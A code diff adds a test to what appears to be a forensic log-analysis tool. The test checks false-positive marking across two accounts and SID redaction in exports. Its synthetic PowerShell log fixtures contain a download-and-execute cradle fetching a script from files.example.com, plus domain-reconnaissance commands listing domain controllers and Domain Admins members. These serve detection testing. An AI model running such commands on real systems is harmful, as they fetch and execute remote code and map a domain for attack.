@@ -8,6 +8,9 @@ import {
   type FalsePositiveMarker,
 } from "../../src/analysis/falsePositive.js";
 import { falsePositiveCover } from "../../src/analysis/falsePositiveCover.js";
+import { createAnonymizer, deriveKnownEntities } from "../../src/analysis/anonymize.js";
+import { parseEvtxXml } from "../../src/analysis/evtxXmlImport.js";
+import { redactedExportPolicy } from "../../src/analysis/redactedExport.js";
 import { buildAnalystContext } from "../../src/analysis/ai/jev/jevDecomposed.js";
 import { foldSynthesisDelta, type DeltaFoldContext } from "../../src/analysis/ai/synthesisMerge.js";
 import { corroborateDefenderEpisodes } from "../../src/analysis/defenderEpisodes.js";
@@ -272,6 +275,46 @@ describe("two rule findings of one title, through the real synthesis fold", () =
     ];
     const next = await synthesise({ ...first, forensicTimeline: events }, [m]);
     expect(shown(next, m)).toContain("f-cmd-10e1");
+  });
+});
+
+// #4212: from the log text on, not from hand-made rows. The account is only in the System block's SID.
+describe("one script run by two accounts on one day, from the imported log", () => {
+  const SID_A = "S-1-5-21-1000000001-1000000002-1000000003-1104";
+  const SID_B = "S-1-5-21-1000000001-1000000002-1000000003-1105";
+  const record = (sid: string, time: string, number: number, script: string): string =>
+    `<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+<System><Provider Name="Microsoft-Windows-PowerShell"/><EventID>4104</EventID>
+<TimeCreated SystemTime="2026-01-10T${time}Z"/><EventRecordID>${number}</EventRecordID>
+<Channel>Microsoft-Windows-PowerShell/Operational</Channel><Computer>SRV-DEMO</Computer>
+<Security UserID="${sid}"/></System><EventData><Data Name="ScriptBlockText">${script}</Data></EventData></Event>`;
+  const CRADLE = "IEX (New-Object Net.WebClient).DownloadString('http://files.example.com/a.ps1')";
+
+  it.each([
+    ["commands", "f-cmd-", `${CRADLE}; nltest /dclist:lab.example.com; Get-ADGroupMember 'Domain Admins'`],
+    ["C2 settings", "f-c2cfg-", `${CRADLE}; ${C2}`],
+  ])("%s: a mark on one leaves the other in view", async (_label, prefix, script) => {
+    const xml = [record(SID_A, "08:00:00", 1, script), record(SID_B, "09:00:00", 2, script)].join("");
+    const rows = parseEvtxXml(`<Events>${xml}</Events>`).events.map((e, i) =>
+      event({ ...e, id: `e${i + 1}` }),
+    );
+    expect(rows.map((e) => e.severity)).toEqual(["Medium", "Medium"]);
+
+    const first = await synthesise(stateWith([], rows), []);
+    const pair = first.findings.filter((f) => f.id.startsWith(prefix));
+    expect(pair).toHaveLength(2);
+    expect(pair[0].title).toBe(pair[1].title);
+
+    const m = mark(pair[0].title, pair[0].id);
+    const next = await synthesise(first, [m]);
+    expect(shown(next, m)).not.toContain(pair[0].id);
+    expect(shown(next, m)).toContain(pair[1].id);
+
+    const told = buildFalsePositiveContext([m], falsePositiveCover(next, [m]));
+    expect(told).toContain(`account ${SID_A}`);
+    expect(told).not.toContain(SID_B);
+    const masked = createAnonymizer(redactedExportPolicy(), deriveKnownEntities(next));
+    expect(masked.apply(`${told}\n${pair[1].description}`)).not.toMatch(/S-1-5-21/);
   });
 });
 
